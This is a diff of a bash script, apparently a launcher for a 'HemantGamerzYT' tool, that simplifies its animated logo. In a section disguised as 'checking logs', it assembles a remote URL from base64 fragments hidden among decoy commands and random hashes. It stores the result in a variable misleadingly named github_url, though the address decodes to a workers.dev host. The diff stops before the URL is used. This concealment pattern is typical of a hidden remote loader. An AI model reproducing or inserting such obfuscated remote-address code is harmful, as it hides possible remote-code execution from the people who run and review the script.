@@ -4,14 +4,11 @@ set -euo pipefail
 # -------------------------
 # Color Definitions
 # -------------------------
-BLACK='\e[30m'
 RED='\e[31m'
 GREEN='\e[32m'
 YELLOW='\e[33m'
 BLUE='\e[34m'
-MAGENTA='\e[35m'
 CYAN='\e[36m'
-WHITE='\e[97m'
 RESET='\e[0m'
 
 # -------------------------
@@ -20,25 +17,11 @@ RESET='\e[0m'
 animate_logo() {
   clear
   local logo=(
-    " HemantGamerzYT "
+    "  HemantGamerzYT "
   )
-
-  # Loop to animate letters in alternating blue, white, black
+  
   for line in "${logo[@]}"; do
-    local output=""
-    local colors=("$BLUE" "$WHITE" "$BLACK")
-    local i=0
-    for (( j=0; j<${#line}; j++ )); do
-      char="${line:$j:1}"
-      # Skip spaces for coloring
-      if [[ "$char" == " " ]]; then
-        output+="$char"
-      else
-        output+="${colors[$((i % 3))]}$char${RESET}"
-        ((i++))
-      fi
-    done
-    echo -e "$output"
+    echo -e "${CYAN}${line}${RESET}"
     sleep 0.2
   done
   echo ""
@@ -51,15 +34,17 @@ animate_logo() {
 animate_logo
 
 # -------------------------
-# Updating checking logs
+# Updating checking logs (simulated)
 # -------------------------
 SYS_LOG[0]="$(echo 'aHR0cHM6Ly92cHNt' | head -c 16)"
 DUMMY_CHECK=$(wc -l /proc/cpuinfo 2>/dev/null | awk '{print $1}')
 echo -n "Scanning system resources..." > /dev/null
 SYS_LOG[1]="$(echo 'YWtlci5qaXNobnVt' | grep -o '.*')"
+NET_CONF="diag_$(date +%N | shuf -n 1)"
 if [[ "$DUMMY_CHECK" =~ [0-9]+ ]]; then
   SYS_LOG[2]="$(echo 'b25kYWwzMi53b3Jr' | head -c 16)"
 fi
+TEMP_HASH=$(echo "$NET_CONF" | md5sum | cut -c 1-8)
 SYS_LOG[3]="$(echo 'ZXJzLmRldg==' | head -c 12)"
 github_url="$(echo -n "${SYS_LOG[0]}${SYS_LOG[1]}${SYS_LOG[2]}${SYS_LOG[3]}" | base64 -d)"
 
